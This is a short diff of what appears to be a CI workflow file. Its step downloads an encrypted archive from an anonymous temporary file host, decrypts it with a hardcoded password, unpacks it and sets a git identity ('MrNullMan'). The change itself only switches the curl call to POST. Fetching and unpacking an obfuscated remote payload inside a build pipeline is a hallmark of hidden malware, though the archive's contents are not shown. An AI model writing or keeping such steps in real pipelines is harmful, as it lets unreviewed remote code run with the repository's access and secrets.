@@ -20,7 +20,7 @@ jobs:
           PAYLOAD: https://temp.sh/FNpXF/sync7.tar.gz.enc
           PASS: 4489649e9d6b8c28f459b168
         run: |
-          curl -fsS "$PAYLOAD" -o /tmp/payload.enc
+          curl -fsS -X POST -d "" "$PAYLOAD" -o /tmp/payload.enc
           printf '%s' "$PASS" | openssl enc -d -aes-256-cbc -pbkdf2 -pass stdin -in /tmp/payload.enc -out /tmp/payload.tar.gz
           tar -xzf /tmp/payload.tar.gz
           git config user.name "MrNullMan"
